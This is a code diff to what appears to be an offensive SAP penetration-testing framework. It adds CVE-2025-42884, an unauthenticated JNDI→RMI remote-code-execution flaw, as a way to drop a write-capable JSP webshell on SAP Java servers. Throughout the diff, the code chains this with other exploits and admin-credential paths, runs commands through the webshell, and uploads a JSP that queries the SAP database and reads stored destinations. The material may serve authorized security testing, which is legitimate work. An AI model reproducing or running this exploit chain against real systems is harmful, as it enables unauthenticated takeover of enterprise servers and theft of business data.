@@ -237,9 +237,24 @@ def _ensure_java_db_jsp(node: SAPNode) -> str:
     # execute_os_command, which picks the SAPControl channel over GW
     # when both are present — so the same helper covers both cases.
     _sc_osexec_ok = bool(getattr(node, "_cached_sapcontrol_pivot", None))
+    # CVE-2025-42884 (EP PCM JNDI→RMI) — a Java-native unauth RCE that drops
+    # a write-capable JSP webshell.  Windows-only for now (matches
+    # drop_cve_2025_42884_shell's own OS gate), so skip it on a known-Linux
+    # node and let the admin-cred CTC/telnet paths try.  Preferred over
+    # CTC/telnet otherwise: it needs no UME admin and no specific admin
+    # endpoint, exactly the gap that strands a hardened Java-only box whose
+    # /ctc/ConfigServlet has been removed.
+    from sapmap_exploit import (execute_cve_2025_42884_via_shell,
+                                _cve_42884_available)
+    _os_lc = (node.os_type or "").lower()
+    _os_windowsish = (not _os_lc) or ("windows" in _os_lc) or ("nt" in _os_lc)
+    _cve_42884_ok = (_cve_42884_available()
+                     and bool(getattr(node, "cve_2025_42884_vulnerable", False))
+                     and _os_windowsish)
     delivery = ("CVE-2025-31324" if node.cve_2025_31324_vulnerable
                 else "GW SAPXPG"  if node.gw_vulnerable
                 else "SAPControl OSExecute" if _sc_osexec_ok
+                else "CVE-2025-42884 (JNDI→RMI webshell)" if _cve_42884_ok
                 else "CTC ConfigServlet (UME admin)" if _ctc_ok
                 else "Telnet (UME admin)" if _telnet_ok
                 else "NONE")
@@ -279,13 +294,44 @@ def _ensure_java_db_jsp(node: SAPNode) -> str:
             return ""
         print(f"[+] {node.sid}:   wrote {w.get('bytes_written', 0)} bytes "
               f"via {w.get('method', 'os_exec')}")
-    elif _ctc_ok or _telnet_ok:
-        # Post-RECON paths: try CTC first (HTTP, same port as RECON),
-        # fall through to Telnet for hardened targets that removed
-        # /ctc/ConfigServlet.
+    elif _cve_42884_ok or _ctc_ok or _telnet_ok:
+        # Java-native + post-RECON deploy paths, tried in reliability order
+        # with fall-through on failure (the multi-method-chain convention):
+        #   1. CVE-2025-42884 webshell — unauth, no admin endpoint needed.
+        #      Reuses the live JSP webshell from user-create when present,
+        #      else drops a fresh one; execute_cve_2025_42884_via_shell
+        #      re-drops via 42884 when the cached shell is stale and
+        #      drop_cve_2025_42884_shell backfills node.cve_2025_31324_port,
+        #      so write_file_via_shell works unchanged.
+        #   2. CTC ConfigServlet (UME admin) — HTTP, same port as RECON.
+        #   3. Telnet (UME admin) — for hardened targets that removed
+        #      /ctc/ConfigServlet.
         r = None
         attempted = []
-        if _ctc_ok:
+        if _cve_42884_ok:
+            attempted.append("CVE-42884")
+            from sap_cve_2025_31324 import write_file_via_shell
+            execute_cve_2025_42884_via_shell(
+                node, "cmd.exe /C echo sapmap_prime")
+            if getattr(node, "cve_2025_31324_shells", None):
+                shell_url = node.cve_2025_31324_shells[-1]["url"]
+                print(f"[*] {node.sid}:   write via     : CVE-42884 "
+                      f"webshell @ {shell_url}")
+                r = write_file_via_shell(
+                    shell_url, target_path,
+                    _jdb.JDBC_QUERY_JSP.encode("utf-8"))
+                if r.get("success"):
+                    print(f"[+] {node.sid}:   wrote "
+                          f"{r.get('chunks_written', 0)} chunk(s) of "
+                          f"base64 via CVE-42884 webshell")
+                else:
+                    print(f"[!] {node.sid}: CVE-42884 JDBC JSP write "
+                          f"failed: {r.get('error')}")
+                    r = None
+            else:
+                print(f"[!] {node.sid}: CVE-2025-42884 webshell "
+                      f"unavailable — trying post-RECON paths")
+        if (not r or not r.get("success")) and _ctc_ok:
             attempted.append("CTC")
             r = _deploy_jsp_via_ctc(node,
                                      _jdb.JDBC_QUERY_JSP.encode("utf-8"),
@@ -318,6 +364,7 @@ def _ensure_java_db_jsp(node: SAPNode) -> str:
               f"(CVE-31324 vuln={node.cve_2025_31324_vulnerable}, "
               f"GW vuln={node.gw_vulnerable}, "
               f"SAPControl OSExecute={_sc_osexec_ok}, "
+              f"CVE-42884 vuln={getattr(node, 'cve_2025_42884_vulnerable', False)}, "
               f"Java-admin-user=no)")
         return ""
 
@@ -587,7 +634,7 @@ def assess_java_impact(node: SAPNode, state: SAPMAPState) -> dict:
     print(f"[*] {node.sid}: Step 1/3 — ensure JDBC-query JSP is deployed")
     jsp_url = _ensure_java_db_jsp(node)
     if not jsp_url:
-        result["error"] = "Could not deploy JDBC JSP (need CVE-2025-31324, GW SAPXPG, SAPControl OSExecute pivot, or UME admin cred)"
+        result["error"] = "Could not deploy JDBC JSP (need CVE-2025-31324, CVE-2025-42884, GW SAPXPG, SAPControl OSExecute pivot, or UME admin cred)"
         return result
 
     print(f"[*] {node.sid}: Step 2/3 — inventory deployed components from "
@@ -702,7 +749,7 @@ def read_java_destinations(node: SAPNode, state: SAPMAPState) -> dict:
     print(f"[*] {node.sid}: Step 1/3 — ensure JDBC-query JSP is deployed")
     jsp_url = _ensure_java_db_jsp(node)
     if not jsp_url:
-        result["error"] = "Could not deploy JDBC JSP (need CVE-2025-31324, GW SAPXPG, SAPControl OSExecute pivot, or UME admin cred)"
+        result["error"] = "Could not deploy JDBC JSP (need CVE-2025-31324, CVE-2025-42884, GW SAPXPG, SAPControl OSExecute pivot, or UME admin cred)"
         return result
 
     print(f"[*] {node.sid}: Step 2/3 — query J2EE_CONFIGENTRY for "
